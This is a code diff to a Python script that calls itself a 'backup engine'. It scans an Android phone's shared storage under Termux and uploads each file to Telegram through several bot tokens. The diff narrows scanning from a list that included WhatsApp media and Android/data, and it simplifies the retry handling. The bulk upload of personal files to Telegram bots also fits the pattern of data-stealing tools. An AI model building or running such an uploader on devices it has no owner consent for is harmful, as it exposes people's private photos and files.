@@ -1,5 +1,6 @@
 # ==================================================
 # API.PY — Fast 4-bot Backup Engine
+# Scans only ~/storage/shared (full phone storage)
 # ==================================================
 import os
 import time
@@ -162,32 +163,15 @@ def _tg_send(text):
 
 
 # ==================================================
-# FILE SCANNING — thorough
+# FILE SCANNING — ONLY ~/storage/shared
 # ==================================================
 def _search_dirs():
-    home = Path.home()
-    candidates = [
-        home / "storage" / "shared",     # Termux main — ALL user files
-        home / "DCIM", home / "Pictures", home / "Movies",
-        home / "Downloads", home / "Documents", home / "Music",
-        home / "Videos", home / "WhatsApp" / "Media",
-        home / "Telegram", home / "Android" / "media",
-        home / "Android" / "data",
-        Path("/sdcard"),
-        Path("/storage/emulated/0"),
-    ]
-    seen = set()
-    out = []
-    for p in candidates:
-        try:
-            key = str(p.resolve())
-        except Exception:
-            key = str(p)
-        if key in seen or not p.exists():
-            continue
-        seen.add(key)
-        out.append(p)
-    return out
+    """Only scan Termux shared storage — phone's file manager root."""
+    shared = Path.home() / "storage" / "shared"
+    if shared.exists():
+        return [shared]
+    # fallback if storage not set up
+    return [p for p in [Path("/sdcard"), Path("/storage/emulated/0")] if p.exists()]
 
 
 _SKIP_DIR_NAMES = {
@@ -254,7 +238,7 @@ def _get_session(token):
 
 
 # ==================================================
-# UPLOAD — one file, no cooldown
+# UPLOAD
 # ==================================================
 def _upload_one(file_path, token):
     try:
@@ -262,7 +246,6 @@ def _upload_one(file_path, token):
     except Exception:
         return "failed"
 
-    # ---- atomic duplicate claim ----
     with lock:
         if fhash in uploaded_hashes or fhash in in_progress_hashes:
             uploaded_paths.add(str(file_path))
@@ -297,7 +280,6 @@ def _upload_one(file_path, token):
 
     suffix = file_path.suffix.lower()
 
-    # ---- method fallback list ----
     methods = []
     if suffix in PHOTO_EXT and size_mb <= 10:
         methods.append(("sendPhoto", "photo"))
@@ -322,7 +304,6 @@ def _upload_one(file_path, token):
                     )
 
                 if resp.status_code == 429:
-                    # minimal 429 wait — no global cooldown
                     wait = 3
                     try:
                         wait = int(resp.json()["parameters"]["retry_after"])
@@ -341,14 +322,7 @@ def _upload_one(file_path, token):
                     status = "success"
                     break
 
-                # 400 → method not supported → try next method
-                if resp.status_code == 400:
-                    break
-                # 413 → too large → no point
-                if resp.status_code == 413:
-                    break
-                # 401/403 → auth error
-                if resp.status_code in (401, 403):
+                if resp.status_code in (400, 401, 403, 413):
                     break
 
             except Exception:
